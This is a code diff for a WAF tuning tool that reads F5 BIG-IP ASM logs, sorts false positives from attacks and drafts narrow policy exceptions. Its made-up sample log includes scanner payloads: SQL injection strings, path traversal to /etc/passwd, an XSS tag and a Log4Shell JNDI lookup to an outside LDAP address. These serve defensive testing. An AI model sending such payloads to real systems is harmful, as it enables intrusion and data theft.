+  for (const s of e.sigs) sig(s, false); for (const s of e.staged) if (!e.sigs.some(x => x.id === s.id)) sig(s, true);
+  for (const c of e.camp) out.push({ key: `c${c}`, kind: 'campaign', viol: 'VIOL_THREAT_CAMPAIGN', what: c, at: { in: '', name: '' }, path: '' });
+  for (const v of e.viols) {
+    if (v === 'VIOL_THREAT_CAMPAIGN' && e.camp.length || v === 'VIOL_ATTACK_SIGNATURE' && e.sigs.length || FOLLOW.test(v) && e.viols.length > 1) continue;
+    const d = e.details.find(x => x.viol === v && x.place && x.place.name), at = d ? { ...d.place } : { in: '', name: '' }; let what = '', path = p;
+    if (PARAM.test(v) && !at.name) { const c = v === 'VIOL_PARAMETER_VALUE_METACHAR' ? e.params.filter(q => q.odd) : e.params; at.in = 'param'; if (c.length === 1) { at.name = c[0].n; at.guess = true; } }
+    if (v === 'VIOL_FILETYPE' || sized(v)) { what = ext(e.path); path = ''; } else if (v === 'VIOL_METHOD') what = e.method; else if (/^VIOL_(HTTP_PROTOCOL|EVASION)$/.test(v)) { what = e.sub[0] || ''; path = ''; }
+    out.push({ key: `${v}|${what}|${at.in}|${at.name}|${path}`, kind: 'viol', viol: v, what, at, path });
+  }
+  return out;
+}
+const uniq = l => [...new Set(l)], avg = l => l.length ? l.reduce((a, b) => a + b, 0) / l.length : null, cnt = (n, w) => `${n} ${n === 1 ? w : `${w}s`}`;
+// Where the log does not say which parameter matched, the requests that point to one parameter decide for the others.
+function agree(E) {
+  const by = new Map(); for (const e of E) for (const s of [...e.sigs, ...e.staged]) { const k = `${e.policy}|${s.id}|${shape(e.path)}`, at = placeOf(e, s); (by.get(k) || by.set(k, []).get(k)).push({ e, s, at }); }
+  for (const l of by.values()) { const names = uniq(l.filter(x => x.at.in === 'param' && x.at.name).map(x => x.at.name)); if (names.length === 1) for (const x of l) if (x.at.in === 'param' && !x.at.name && x.e.params.some(p => p.n === names[0])) x.at = { in: 'param', name: names[0], guess: true }; for (const x of l) (x.e.at_ ||= {})[x.s.id] = x.at; }
+}
+function groupsOf(L) {
+  const by = new Map(); agree(L.events);
+  for (const e of L.events) { e.keys = []; for (const f of findings(e)) { const k = `${e.policy}|${f.key}`; e.keys.push(k); const g = by.get(k) || by.set(k, { id: k, policy: e.policy, ...f, staged: true, guess: false, events: [] }).get(k); if (!g.events.includes(e)) g.events.push(e); g.staged = g.staged && !!f.staged; g.guess = g.guess || !!f.at.guess; if (f.at.match && !g.at.match) g.at.match = f.at.match; if (f.sig && f.sig.name && !g.sig.name) g.sig = f.sig; } }
+  const G = [...by.values()], seen = new Map(); for (const e of L.events) { const k = `${e.policy}|${shape(e.path)}`; seen.set(k, (seen.get(k) || 0) + 1); }
+  G.forEach((g, i) => { g.n = i; Object.assign(g, judge(g, seen.get(`${g.policy}|${g.path}`) || 0)); g.title = g.kind === 'sig' ? g.sig.name || `Signature ${g.sig.id}` : g.kind === 'campaign' ? `Threat campaign: ${g.what}` : nameOf(g.viol); g.draft = draft(g); });
+  const R = { fp: 0, look: 1, attack: 2 }; return G.sort((a, b) => R[a.verdict] - R[b.verdict] || b.events.length - a.events.length || a.n - b.n);
+}
+function judge(g, onPage) {
+  const bad = g.events.filter(e => e.attack.length), ok = g.events.filter(e => !e.attack.length), who = uniq(ok.map(e => e.who)).length, days = uniq(ok.filter(e => !Number.isNaN(e.at)).map(e => new Date(e.at).toISOString().slice(0, 10))).length, users = uniq(ok.map(e => e.user).filter(Boolean)).length, rate = avg(ok.map(e => e.rating).filter(Boolean)), why = []; let s = 0;
+  const add = (n, t) => { s += n; why.push({ side: n > 0 ? 'fp' : n < 0 ? 'attack' : '', t }); };
+  if (ok.length) {
+    if (who >= 3) add(who >= 10 ? 3 : who >= 5 ? 2 : 1, `${who} different clients trip it, without anything else suspicious`); else add(0, `Only ${cnt(who, 'client')} without other signs of an attack`);
+    if (users) add(users >= 2 ? 2 : 1, `${cnt(users, 'signed-in user')} among them`);
+    if (rate !== null) { if (rate <= 2) add(2, `BIG-IP rates these requests ${rate.toFixed(1)} of 5: likely a false positive`); else if (rate >= 4) add(-2, `BIG-IP rates these requests ${rate.toFixed(1)} of 5: likely a threat`); else add(0, `BIG-IP rates these requests ${rate.toFixed(1)} of 5: needs a look`); }
+    if (days >= 2 && who >= 2) add(1, `Spread over ${days} days`);
+    if (g.path && who >= 3 && onPage >= 5 && ok.length / onPage >= .5) add(2, `${Math.round(ok.length / onPage * 100)}% of the ${onPage} logged requests to this page trip it`);
+  }
+  if (bad.length) { const c = new Map(); for (const e of bad) for (const a of e.attack) c.set(a, (c.get(a) || 0) + 1); why.unshift({ side: 'attack', t: `${bad.length} of ${cnt(g.events.length, 'request')} from ${cnt(uniq(bad.map(e => e.who)).length, 'client')} ${bad.length === 1 ? 'looks' : 'look'} like an attack: ${[...c].sort((a, b) => b[1] - a[1]).slice(0, 3).map(x => x[0]).join(', ')}` }); }
+  const verdict = g.kind === 'campaign' || bad.length && !ok.length ? 'attack' : bad.length ? s >= 3 ? 'look' : bad.length >= ok.length ? 'attack' : 'look' : s >= 3 ? 'fp' : s <= -2 ? 'attack' : 'look';
+  return { verdict, why, bad: bad.length, ok: ok.length, clients: uniq(g.events.map(e => e.who)).length, score: s, mixed: bad.length > 0 && ok.length > 0, rating: avg(g.events.map(e => e.rating).filter(Boolean)), first: Math.min(...g.events.map(e => e.at).filter(x => !Number.isNaN(x))), last: Math.max(...g.events.map(e => e.at).filter(x => !Number.isNaN(x))) };
+}
+
+/* The narrowest exception BIG-IP has for a group: { mods, how, scope } or { none: why there is none } */
+const hex = c => `0x${c.charCodeAt(0).toString(16).padStart(2, '0')}`;
+function draft(g) {
+  const legit = g.events.filter(e => !e.attack.length), E = legit.length ? legit : g.events, wild = g.path.includes('*'), protos = uniq(E.map(e => e.proto)), proto = protos.length === 1 ? protos[0] : 'https', U = { name: g.path, method: '*', protocol: proto, type: wild ? 'wildcard' : 'explicit' }, page = wild ? `pages like ${g.path}` : g.path;
+  const mod = (entityType, entity, entityChanges, description) => ({ action: 'update-append', entityType, entity, entityChanges, description }), many = protos.length > 1 ? ' The log has this page over HTTP and HTTPS: add a second one for the other.' : '';
+  const urlOf = extra => mod('url', { name: g.path, method: '*', protocol: proto }, { type: U.type, ...(wild ? { wildcardIncludesSlash: false } : {}), performStaging: false, isAllowed: true, ...extra }, '');
+  const paramOf = extra => mod('parameter', { name: g.at.name, level: 'url', url: U }, { type: 'explicit', performStaging: false, ...extra }, '');
+  const done = (m, d, scope, how, wide) => ({ mods: [{ ...m, description: d }], scope: scope + many, how, wide: !!wide });
+  if (g.kind === 'campaign') return { none: 'A threat campaign is a known attack. There is nothing to except: keep it blocking.' };
+  if (g.kind === 'sig') {
+    const o = { signatureOverrides: [{ signatureId: +g.sig.id, enabled: false }] }, n = `signature ${g.sig.id}`, x = g.at;
+    if (x.in === 'param' && x.name) return done(paramOf({ ...o, attackSignaturesCheck: true }), `False positive: ${n} on parameter ${x.name} of ${g.path}`, `Only ${n}, only in parameter ${x.name}, only on ${page}. Every other signature still checks it.`, 'Security > Application Security > Parameters > the parameter > Attack Signatures');
+    if (x.in === 'header' && x.name) return done(mod('header', { name: x.name }, { type: 'explicit', checkSignatures: true, ...o }, ''), `False positive: ${n} in header ${x.name}`, `Only ${n}, only in the ${x.name} header, on every page: BIG-IP has no header exception per page.`, 'Security > Application Security > Headers > HTTP Headers > Attack Signatures', true);
+    if (x.in === 'cookie' && x.name) return done(mod('cookie', { name: x.name }, { type: 'explicit', attackSignaturesCheck: true, ...o }, ''), `False positive: ${n} in cookie ${x.name}`, `Only ${n}, only in the cookie ${x.name}.`, 'Security > Application Security > Headers > Cookies > Attack Signatures');
+    if (x.in === 'url') return done(urlOf({ attackSignaturesCheck: true, ...o }), `False positive: ${n} on ${g.path}`, `Only ${n}, only in the URL of ${page}.`, 'Security > Application Security > URLs > the URL > Attack Signatures');
+    if (x.in === 'json') return { none: 'The match is in a JSON body. Add the override to the JSON profile this URL uses, under Attack Signatures, for this signature only.' };
+    return { none: 'The log does not say in which parameter or header the signature matched. Add violation_details to the logging profile, or open one request on the BIG-IP by its support ID: an exception made without that would be too wide.' };
+  }
+  const v = g.viol, w = g.what;
+  if (v === 'VIOL_FILETYPE') return w === 'no_ext' || !/^[\w-]{1,20}$/.test(w) ? { none: 'Allow this file type by hand: its name is unusual.' } : done(mod('filetype', { name: w }, { type: 'explicit', allowed: true, performStaging: false }, ''), `Allow file type ${w}`, `Allows files that end in .${w}. The other file types stay as they are.`, 'Security > Application Security > File Types > Allowed File Types');
+  if (v === 'VIOL_URL') return done(urlOf({}), `Allow ${g.path}`, `Allows ${page} only.`, 'Security > Application Security > URLs > Allowed URLs');
+  if (v === 'VIOL_METHOD') return done(urlOf({ methodsOverrideOnUrlCheck: true, methodOverrides: [{ method: w, allowed: true }] }), `Allow ${w} on ${g.path}`, `Allows ${w} on ${page} only. It stays illegal everywhere else.`, 'Security > Application Security > URLs > the URL > Methods Enforcement');
+  if (sized(v)) { const [k, check, field, label] = LEN[v], max = Math.max(...E.map(e => e.len[k])), to = Math.ceil(max * 1.2 / 64) * 64; return done(mod('filetype', { name: w }, { type: 'explicit', allowed: true, [check]: true, [field]: to }, ''), `Longest ${label} seen for ${w}: ${max}`, `Raises the ${label} limit of file type ${w} to ${to} bytes. The longest legitimate one in this log is ${max}. BIG-IP sets this limit per file type, not per page.`, 'Security > Application Security > File Types > Allowed File Types', true); }
+  if (PARAM.test(v)) {
+    if (!g.at.name) return { none: 'The log does not say which parameter it was. Add violation_details to the logging profile, or look one request up by its support ID.' };
+    const P = E.map(e => e.params.find(p => p.n === g.at.name)).filter(Boolean), s = `, only in parameter ${g.at.name}, only on ${page}.`, gui = 'Security > Application Security > Parameters > the parameter';
+    if (v === 'VIOL_PARAMETER') return done(paramOf({}), `Allow parameter ${g.at.name} on ${g.path}`, `Allows the parameter ${g.at.name} on ${page} only.`, gui);
+    if (v === 'VIOL_PARAMETER_VALUE_LENGTH' && P.length) { const max = Math.max(...P.map(p => p.len)), to = Math.ceil(max * 1.2 / 16) * 16; return done(paramOf({ valueType: 'user-input', checkMaxValueLength: true, maximumLength: to }), `Longest legitimate value of ${g.at.name}: ${max}`, `Raises the length limit to ${to}${s} The longest legitimate value here has ${max}.`, gui); }
+    if (v === 'VIOL_PARAMETER_VALUE_METACHAR' && P.length) { const all = P.reduce((a, p) => a.filter(c => p.chars.includes(c)), [...P[0].chars]).filter(c => c.charCodeAt(0) < 128); return all.length && all.length <= 2 ? done(paramOf({ metacharsOnParameterValueCheck: true, valueMetacharOverrides: all.map(c => ({ metachar: hex(c), isAllowed: true })) }), `Allow ${all.map(hex).join(' and ')} in ${g.at.name}`, `Allows ${all.map(c => `${c} (${hex(c)})`).join(' and ')}${s}`, `${gui} > Value Meta Characters`) : { none: `The values hold ${all.length ? `several special characters (${all.slice(0, 8).join(' ')})` : 'different special characters'}, and the log does not say which one is illegal. Look one request up by its support ID and allow only that character on parameter ${g.at.name}.` }; }
+    if (v === 'VIOL_PARAMETER_EMPTY_VALUE') return done(paramOf({ allowEmptyValue: true }), `Allow an empty ${g.at.name}`, `Allows an empty value${s}`, gui);
+    if (v === 'VIOL_PARAMETER_REPEATED') return done(paramOf({ allowRepeatedParameterName: true }), `Allow ${g.at.name} more than once`, `Allows the name more than once${s}`, gui);
+    return { none: `Correct the definition of parameter ${g.at.name} on ${page}: this violation means the value does not fit its data type or list.` };
+  }
+  if (/^VIOL_(HTTP_PROTOCOL|EVASION)$/.test(v)) return { none: `${w ? `The check is "${w}". ` : ''}BIG-IP switches this check on or off for the whole policy, not for one page. Correct the client if you can.` };
+  if (FOLLOW.test(v)) return { none: 'This violation only repeats the rating of the request. Handle the check that caused the rating.' };
+  if (/COOKIE/.test(v)) return { none: 'Find out which cookie it is by the support ID, then change only that cookie from Enforced to Allowed.' };
+  if (/IP|GEOLOCATION/.test(v)) return { none: 'If the client is known, add its own address as an IP address exception. Do not switch the check off.' };
+  return { none: 'There is no exception this page can write safely for this violation. Look one request up by its support ID.' };
+}
+/* What a set of accepted exceptions does to the requests in this log. */
+function effect(L, G, chosen) {
+  const on = new Set(chosen), hits = L.events.filter(e => e.keys.length), free = hits.filter(e => e.keys.every(k => on.has(k)));
+  return { hits: hits.length, blocked: hits.filter(e => e.status === 'blocked').length, freed: free.length, freedBlocked: free.filter(e => e.status === 'blocked').length, freedBad: free.filter(e => e.attack.length), left: hits.length - free.length };
+}
+// One "modifications" list per policy; two exceptions for one entity become one entry.
+function modifications(G, chosen) {
+  const by = new Map();
+  for (const g of G) if (chosen.includes(g.id) && g.draft.mods) for (const m of g.draft.mods) {
+    const l = by.get(g.policy) || by.set(g.policy, []).get(g.policy), same = l.find(x => x.entityType === m.entityType && JSON.stringify(x.entity) === JSON.stringify(m.entity));
+    if (!same) { l.push(structuredClone(m)); continue; }
+    for (const [k, v] of Object.entries(m.entityChanges)) same.entityChanges[k] = Array.isArray(v) && Array.isArray(same.entityChanges[k]) ? [...same.entityChanges[k], ...v.filter(x => !same.entityChanges[k].some(y => JSON.stringify(x) === JSON.stringify(y)))] : v;
+    if (!same.description.includes(m.description)) same.description += `. ${m.description}`;
+  }
+  return [...by].map(([policy, modifications]) => ({ policy, modifications }));
+}
+
+return { readLog, groupsOf, effect, modifications, shape, details, nameOf, cnt, uniq };
+})();
+/* ---------- Sample: a made-up log of two days ---------- */
+const WAF_LOG_SAMPLES = (() => {
+  const L = []; let id = 7000000001, t = Date.parse('2026-03-02T08:00:00Z');
+  const row = o => { t += o.gap || 1500e3; const u = o.uri || '/', q = u.includes('?') ? u.slice(u.indexOf('?') + 1) : '', body = o.body || '', req = `${o.method || 'GET'} ${u} HTTP/1.1\\r\\nHost: shop.example.com\\r\\nUser-Agent: ${o.ua || 'Mozilla/5.0 (Windows NT 10.0; Win64; x64)'}\\r\\nCookie: SESSIONID=8f1c2e77\\r\\n${body ? `Content-Type: ${o.type || 'application/x-www-form-urlencoded'}\\r\\nContent-Length: ${body.length}\\r\\n` : ''}\\r\\n${body}`;
+    L.push(`<131>ASM:unit_hostname="waf1.example.com",policy_name="/Common/shop_policy",violations="${o.v || ''}",support_id="${id++}",request_status="${o.st || (o.v ? 'blocked' : 'passed')}",response_code="${o.v && !o.st ? 0 : 200}",ip_client="${o.ip}",method="${o.method || 'GET'}",protocol="HTTPS",query_string="${q}",x_forwarded_for_header_value="N/A",sig_ids="${o.sig || ''}",sig_names="${(o.sn || '').replace(/"/g, '%22')}",date_time="${new Date(t).toISOString().slice(0, 19).replace('T', ' ')}",severity="${o.v ? 'Critical' : 'Informational'}",attack_type="",geo_location="${o.geo || 'DE'}",ip_address_intelligence="${o.ipi || 'N/A'}",username="${o.user || 'N/A'}",sub_violations="${o.sub || ''}",violation_rating="${o.r || 0}",threat_campaign_names="${o.tc || ''}",vs_name="/Common/vs_shop",uri="${u.split('?')[0]}",request="${req.replace(/"/g, '%22')}"`); };
+  const ip = n => `198.51.100.${n}`, SEL = 'SQL-INJ select from (Parameter)', enc = s => encodeURIComponent(s).replace(/%20/g, '+');
+  const words = ['please select a size from the list', 'I select from the menu and it fails', 'could not select item from cart', 'select colour from picture does nothing', 'how do I select from two addresses?'];
+  for (let i = 0; i < 14; i++) row({ ip: ip(10 + i), method: 'POST', uri: '/support/ticket', body: `subject=Help&comment=${enc(words[i % 5])}&password=not-shown`, v: 'Attack signature detected', sig: '200002147', sn: SEL, r: 2, user: i % 3 ? `user${i}` : '' });
+  for (let i = 0; i < 9; i++) row({ ip: ip(40 + i), uri: `/img/banner${i}.webp`, v: 'Illegal file type', r: 1 });
+  for (let i = 0; i < 7; i++) row({ ip: ip(60 + i), method: 'PATCH', uri: `/api/orders/${4100 + i}`, body: '{"status":"cancelled"}', type: 'application/json', v: 'Illegal method', r: 2, user: `user${i}` });
+  for (const [i, n] of ["O'Brien", "D'Angelo", "O'Neill", "O'Hara", "L'Oreal", "O'Connor"].entries()) row({ ip: ip(80 + i), method: 'POST', uri: '/account/profile', body: `last_name=${encodeURIComponent(n).replace(/'/g, '%27')}&country=IE`, v: 'Illegal meta character in value', r: 2, geo: 'IE' });
+  const bot = { ip: '203.0.113.66', ua: 'sqlmap/1.8#stable', gap: 2e3, geo: 'N/A', r: 5 };
+  for (const [u, s, n] of [["/search?q=1'+UNION+SELECT+1,2,3--", '200002736', "SQL-INJ ' UNION SELECT (Parameter)"], ["/search?q=1'+or+'1'='1", '200002419', 'SQL-INJ always true (Parameter)'], ['/product?id=1;DROP+TABLE+users', '200002253', 'SQL-INJ DROP TABLE (Parameter)'], ['/product?id=../../../../etc/passwd', '200007000', 'Directory traversal (Parameter)'], ['/product?id=<script>alert(1)<\/script>', '200000098', 'XSS script tag (Parameter)'], ["/search?q=1'+AND+SLEEP(5)--", '200002473', 'SQL-INJ sleep (Parameter)']]) row({ ...bot, uri: u.replace(/</g, '%3C').replace(/>/g, '%3E').replace(/'/g, '%27'), v: 'Attack signature detected', sig: s, sn: n });
+  for (const [i, q] of ['european union rules on how to select a supplier', 'trade union guide: how members select a pension?', 'credit union, best way to select a loan'].entries()) row({ ip: ip(130 + i), uri: `/search?q=${enc(q)}`, v: 'Attack signature detected', sig: '200002736', sn: "SQL-INJ ' UNION SELECT (Parameter)", r: 2, user: `user${20 + i}` });
+  row({ ip: '203.0.113.91', uri: '/?x=%24%7Bjndi:ldap://203.0.113.91/a%7D', v: 'Attack signature detected,Threat campaign detected', sig: '200104768', sn: 'JNDI injection (Parameter)', tc: 'Log4Shell scanning', r: 5, ipi: 'Scanners' });
+  for (let i = 0; i < 5; i++) row({ ip: '192.0.2.25', uri: '/health', ua: 'Wget/1.21', v: 'Attack signature detected', sig: '200021069', sn: 'Automated client access "wget"', st: 'alerted', r: 3 });
+  for (let i = 0; i < 2; i++) row({ ip: `203.0.113.${120 + i}`, uri: '/', v: 'HTTP protocol compliance failed', sub: 'HTTP protocol compliance failed:Host header contains IP address', r: 3 });
+  for (let i = 0; i < 12; i++) row({ ip: ip(100 + i), uri: ['/', '/product?id=12', '/support/ticket'][i % 3] });
+  return [{ name: 'Web shop, two days', note: `made up: ${L.length} requests, one scanner`, text: L.join('\n') }];
+})();
+
+/* ---------- Toolkit bus ----------
+ * Lets the tools in the F5 Toolkit shell hand configs to each other and jump between tabs.
+ * Messages go only between this frame and the shell page (same origin, postMessage). Nothing is
+ * stored or sent anywhere else. Opened on its own (not in the shell), every call does nothing.
+ */
+const BUS = (() => {
+  const NAMES = { start: 'Start page', lesson: 'TraceLesson', blast: 'BlastBoard', ruletwin: 'RuleTwin', cipherlab: 'CipherLab', waftune: 'WAF Tuner', cve: 'CVE Matcher', cutover: 'CutoverPilot', forge: 'PostmortemForge', apm: 'APM visualizer', ltm: 'LTM viewer', gtm: 'GTM viewer', net: 'Network view', afm: 'Firewall viewer', path: 'Path tracer', ha: 'HA pair check', upgrade: 'Upgrade readiness', fix: 'Fix commands', sanitize: 'Sanitizer', report: 'Handover report', drift: 'Drift over time', dns: 'DNS end to end', as3view: 'AS3 declaration', fleet: 'Fleet view', search: 'Fleet search', harden: 'Hardening check', pcap: 'Packet capture', replay: 'ChronoPacket', policy: 'iRule to policy', tonginx: 'LTM to NGINX', waf: 'WAF policy', ssl: 'SSL report', health: 'Health report', irule: 'iRule analyzer', diff: 'Config diff', review: 'Change review', ask: 'Ask about a config', as3: 'AS3 converter', logs: 'Log timeline' };
+  const embedded = window.parent !== window;
+  let me = '', o = null, lastShared = '', box = null, hideT = 0;
+  const asked = new Map();
+  const post = m => { if (embedded) window.parent.postMessage({ f5tk: 1, ...m }, location.origin); };
+  // Cmd/Ctrl-K opens the toolkit's tool switcher, even while a tool has the keyboard.
+  if (embedded) addEventListener('keydown', e => { if ((e.metaKey || e.ctrlKey) && !e.altKey && e.key.toLowerCase() === 'k') { e.preventDefault(); post({ type: 'palette' }); } });
+  // A file of megabytes in a textarea makes the page slow to lay out and impossible to edit, so
+  // above 1 MB the box shows the start of it, read-only, and value still gives the whole text.
+  const BIG = 1 << 20, SHOWN = 200000;
+  function bigText(el) {
+    if (!el || el.tagName !== 'TEXTAREA' || el.bigText) return;
+    const d = Object.getOwnPropertyDescriptor(HTMLTextAreaElement.prototype, 'value');
+    let full = null;
+    Object.defineProperty(el, 'value', {
+      configurable: true,
+      get() { return full !== null ? full : d.get.call(el); },
+      set(v) {
+        v = String(v ?? '');
+        if (v.length > BIG) { full = v; d.set.call(el, `${v.slice(0, SHOWN)}\n\n# ... ${(v.length / 2 ** 20).toFixed(1)} MB in all. Only the start is shown here, but the whole file is read. Clear the box to paste again.`); el.readOnly = true; }
+        else { full = null; d.set.call(el, v); el.readOnly = false; }
+      },
+    });
+    el.bigText = true;
+    if (d.get.call(el).length > BIG) el.value = d.get.call(el);
+  }
+  const own = () => { const t = o.getText(); return !!t.trim() && !(o.samples || []).includes(t); };
+  const escB = s => String(s).replace(/[&<>"']/g, c => ({ '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;' }[c]));
+  // A small bar at the top of the tool: a message and some buttons.
+  function bar(msg, actions = [], ms = 0) {
+    if (!box) {
+      box = document.createElement('div'); box.setAttribute('role', 'status');
+      box.setAttribute('style', 'position:fixed;top:10px;left:50%;transform:translateX(-50%);z-index:90;max-width:min(680px,calc(100vw - 20px));background:#1d222b;border:1px solid #8fa2ff;border-radius:10px;padding:10px 12px;display:flex;gap:10px;align-items:center;flex-wrap:wrap;box-shadow:0 10px 30px #000b;font:14px/1.4 system-ui,-apple-system,Segoe UI,Roboto,sans-serif;color:#e8ebf0');
+      document.body.append(box);
+    }
+    clearTimeout(hideT);
+    box.innerHTML = `<span style="flex:1 1 240px">${escB(msg)}</span>` + [...actions, ['Dismiss', null]].map(([t], i) => `<button data-bus="${i}" style="height:32px;padding:0 12px;border-radius:6px;border:1px solid ${i === 0 && actions.length ? '#8fa2ff' : '#3d4653'};background:${i === 0 && actions.length ? '#2a3350' : '#191d24'};color:#e8ebf0;cursor:pointer;font:inherit">${escB(t)}</button>`).join('');
+    box.hidden = false;
+    box.onclick = e => { const b = e.target.closest('[data-bus]'); if (!b) return; box.hidden = true; const a = [...actions, ['Dismiss', null]][+b.dataset.bus][1]; if (a) a(); };
+    if (ms) hideT = setTimeout(() => { if (box) box.hidden = true; }, ms);
+  }
+  function receive(m) {
+    if (!o.accepts || !o.accepts(m.text) || m.text === o.getText()) return;
+    const label = `${m.name || 'The config'} from the ${NAMES[m.from] || 'other tab'}`;
+    if (o.custom) { o.custom(m, label, bar); return; }
+    if (!own()) { o.load(m.text, m.name || ''); bar(`Showing ${label}.`, [], 4000); return; }
+    bar(`${label} can be shown here.`, [['Show it', () => o.load(m.text, m.name || '')]]);
+  }
+  function focus(f, from) {
+    if (!o.focus) return;
+    const go = () => setTimeout(() => o.focus(f), 30);
+    if (!f.text || f.text === o.getText()) { go(); return; }
+    const load = () => { o.load(f.text, f.name || ''); go(); };
+    if (!own()) { load(); return; }
+    bar(`The ${NAMES[from] || 'other tab'} wants to show ${f.label || 'an object'} from its own config, which is not the one loaded here.`, [['Load that config and show it', load]]);
+  }
+  addEventListener('message', e => {
+    if (!embedded || e.source !== window.parent || e.origin !== location.origin || !e.data || e.data.f5tk !== 1 || !o) return;
+    const m = e.data;
+    if (m.type === 'ping') post({ type: 'hello', tool: me });
+    else if (m.type === 'shared') receive(m);
+    else if (m.type === 'answer' && asked.has(m.name)) { const [yes, no] = asked.get(m.name); asked.delete(m.name); if (m.focus && m.focus.error) no(new Error(String(m.focus.error))); else yes(m.focus || {}); }
+    else if (m.type === 'load') {
+      if (m.pair && o.loadPair) { o.loadPair(m.pair); bar(o.pairNote ? o.pairNote(m.pair) : m.pair.length > 1 ? `Comparing ${m.pair[0].name} with ${m.pair[1].name}.` : `Showing ${m.pair[0] ? m.pair[0].name : 'it'}.`, [], 4000); }
+      else if (typeof m.text === 'string' && o.load) { o.load(m.text, m.name || ''); bar(`Opened ${m.name || 'the file'}.`, [], 3500); }
+    }
+    else if (m.type === 'focus') focus(m.focus || {}, m.from);
+  });
+  return {
+    embedded, names: NAMES, bar,
+    // tool, kind, getText(), load(text, name), samples, accepts(text), focus(f), custom(m, label, bar), input (textarea to watch)
+    attach(opts) {
+      me = opts.tool; o = opts;
+      if (!embedded) return;
+      bigText(o.input);
+      if (o.input) { let t; o.input.addEventListener('input', () => { clearTimeout(t); t = setTimeout(() => { if (own()) this.loaded(o.input.value, 'pasted config'); }, 1200); }); }
+      post({ type: 'hello', tool: me });
+    },
+    // Share something other than this tool's own input (the AS3 viewer shares the tmsh it writes).
+    share(kind, text, name) { if (!embedded || !me || !text) return; post({ type: 'share', tool: me, kind, text, name: name || '' }); },
+    // Call when the person loads their own content (a file, or pasted text).
+    loaded(text, name) { if (!embedded || !o || !o.kind || !text || !text.trim() || text === lastShared) return; lastShared = text; post({ type: 'share', tool: me, kind: o.kind, text, name: name || '' }); },
+    open(tool, f) { if (embedded) post({ type: 'open', tool: me, target: tool, focus: f || {} }); },
+    // Load content into another tab and switch to it, as the Start page does: the person asked for
+    // exactly this, so it replaces what that tab shows. The config is also shared with every tab.
+    // The AI tab has no network of its own: the shell asks the LabForge backend for it, and answers here.
+    ask(payload) { return new Promise((yes, no) => { if (!embedded || !me) { no(new Error('Open this page inside the toolkit to ask.')); return; } const id = `${Date.now()}-${Math.random()}`; asked.set(id, [yes, no]); post({ type: 'ask', tool: me, name: id, focus: payload }); }); },
+    deliver(tool, p) { if (embedded && p && (p.text || p.pair)) post({ type: 'deliver', tool: me, target: tool, text: p.text, name: p.name || '', pair: p.pair }); },
+  };
+})();
+/* ---------- Page plumbing shared by the tool pages ----------
+ * The config panel toggle, keyboard shortcuts ("/" filters, Escape closes the export menu), the
+ * export menu, a toast, saving a file (through the host's downloads API when there is one, else
+ * an anchor), and dropping files anywhere on the page. A tool page includes this before its ui.js
+ * and keeps only what is its own. A page whose <body> has data-panel="own" runs its own panels
+ * and keys (the LTM, GTM and APM pages have two panels); it gets the rest.
+ */
+const $ = id => document.getElementById(id);
+const esc = s => String(s).replace(/[\u0000-\u0008\u000b\u000c\u000e-\u001f]/g, '').replace(/[&<>"']/g, c => ({ '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;' }[c]));
+const PAGE = (() => {
+  let tt;
+  const toast = m => { const t = $('toast'); if (!t) return; t.textContent = m; t.hidden = false; clearTimeout(tt); tt = setTimeout(() => t.hidden = true, 3500); };
+  let dl = null; if (window.claude && claude.use) claude.use('downloads').then(d => dl = d, () => {});
+  const closeMenu = () => { if ($('exp')) $('exp').open = false; };
+  async function save(filename, data, type) {
+    closeMenu(); const blob = data instanceof Blob ? data : new Blob([data], { type });
+    if (dl) { try { await dl.save({ filename, data: blob }); } catch { toast('The file was not saved.'); } return; }
+    const a = document.createElement('a'); a.href = URL.createObjectURL(blob); a.download = filename; document.body.append(a); a.click(); a.remove(); setTimeout(() => URL.revokeObjectURL(a.href), 5000);
+  }
+  const auto = document.body.dataset.panel !== 'own';
+  function showCfg(on) { if (!$('cfg')) return; $('cfg').hidden = !on; if ($('tCfg')) $('tCfg').setAttribute('aria-expanded', on); }
+  if (auto && $('tCfg')) $('tCfg').onclick = () => showCfg($('cfg').hidden);
+  if (auto) for (const b of document.querySelectorAll('[data-close]')) b.onclick = () => showCfg(false);
+  if (auto) addEventListener('keydown', e => {
+    if (e.target.closest && e.target.closest('input,textarea,select') || e.metaKey || e.ctrlKey || e.altKey) return;
+    if (e.key === '/' && $('q')) { e.preventDefault(); $('q').focus(); } else if (e.key === 'Escape') closeMenu();
+  });
+  addEventListener('pointerdown', e => { if (!e.target.closest('#exp')) closeMenu(); });
+  // Files dropped anywhere on the page; the drop overlay shows while they are over it.
+  function onDrop(cb) {
+    let depth = 0; const hasF = e => e.dataTransfer && [...e.dataTransfer.types].includes('Files'), shade = on => { if ($('drop')) $('drop').hidden = !on; };
+    addEventListener('dragenter', e => { if (hasF(e)) { e.preventDefault(); depth++; shade(true); } });
+    addEventListener('dragover', e => { if (hasF(e)) e.preventDefault(); });
+    addEventListener('dragleave', e => { if (hasF(e) && --depth <= 0) { depth = 0; shade(false); } });
+    addEventListener('drop', e => { if (!hasF(e)) return; e.preventDefault(); depth = 0; shade(false); cb([...e.dataTransfer.files]); });
+    return () => { depth = 0; shade(false); };
+  }
+  // Panels that scroll can be reached with the keyboard.
+  for (const id of ['stat', 'map', 'tbl', 'fi', 'flow']) { const el = $(id); if (el && !el.hasAttribute('tabindex')) el.tabIndex = 0; }
+  if (auto) showCfg(innerWidth >= 1280);
+  return { toast, save, showCfg, onDrop, closeMenu };
+})();
+const { toast, save } = PAGE;
+// On a phone the buttons in the header shrink to their icon. The name stays for screen readers.
+for (const l of document.querySelectorAll('.lbl')) { const b = l.closest('button,summary'); if (b && !b.hasAttribute('aria-label')) b.setAttribute('aria-label', l.textContent.trim()); }
+/* ---------- Interface ---------- */
+const src = $('src'), M = TUNER, { cnt } = M;
+let L = null, G = [], view = 'groups', said = new Map(), chosen = new Set(), opened = new Set(), allAttacks = false;
+const verdict = g => said.get(g.id) || g.verdict, picked = () => G.filter(g => chosen.has(g.id) && g.draft.mods && verdict(g) !== 'attack').map(g => g.id);
+function read() { L = src.value.trim() ? M.readLog(src.value) : null; G = L ? M.groupsOf(L) : []; const have = new Set(G.map(g => g.id)); for (const k of [...said.keys()]) if (!have.has(k)) said.delete(k); chosen = new Set(G.filter(g => g.draft.mods && verdict(g) === 'fp').map(g => g.id)); }
